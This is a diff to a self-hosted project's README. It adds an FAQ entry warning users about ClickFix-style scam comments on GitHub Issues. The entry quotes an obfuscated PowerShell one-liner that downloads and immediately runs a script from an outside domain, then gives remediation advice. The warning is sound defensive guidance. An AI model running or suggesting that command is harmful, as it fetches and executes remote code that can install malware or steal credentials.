@@ -169,6 +169,24 @@ No. This project is a **self-hosted application**, not a hosted generation servi
 
 Please keep Issues for what they are for: **bug reports** (error message, task type, failed step — the in-app failure panel fills all of that in for you) and **feature requests**. If a prompt gives you poor results *inside the app*, that is a prompting/model question — include the prompt, mode, model and resolution you used and we'll take a look.
 
+### A comment on a GitHub Issue told me to run a PowerShell command — is that official?
+
+No. Maintainers never ask you to paste commands into PowerShell, Terminal, or "Run" to fix a task. Comments that look like this are **not from us**, even when they claim to be "the same fix that worked for me":
+
+```powershell
+iex (irm ("sf{0}scan.{1}bs" -f "c","s"))
+```
+
+This is a classic **ClickFix-style scam**: `irm` downloads a script from an unfamiliar domain and `iex` executes it immediately, which can install malware or steal credentials. Never run it, and do not copy the link into a browser either.
+
+What to do instead:
+
+- Treat any "run this command" reply as hostile unless it comes from the repository maintainer in an official guide.
+- Use the in-app failure panel (Copy Diagnostic Info / Report a problem) or reply here with the version, task type, failed step, error text and Task ID.
+- If you already ran such a command, disconnect from the network, run a full antivirus scan, and change the passwords/tokens stored on that machine.
+
+We hide such comments as spam when we find them. If you see one, please report it to GitHub as abuse.
+
 ### How do I get help or report issues?
 
 Feedback is available both in-app and on the official site:
